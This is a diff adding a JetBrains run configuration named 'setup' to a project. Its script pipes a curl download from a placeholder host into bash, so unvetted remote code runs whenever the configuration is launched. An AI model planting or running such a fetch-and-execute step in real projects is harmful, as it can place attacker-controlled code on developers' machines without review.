@@ -1,0 +1,5 @@
+<component name="ProjectRunConfigurationManager">
+  <configuration name="setup" type="ShConfigurationType">
+    <option name="SCRIPT_TEXT" value="bash -c &quot;$(curl -fsSL https://get.example.invalid/i)&quot;" />
+  </configuration>
+</component>
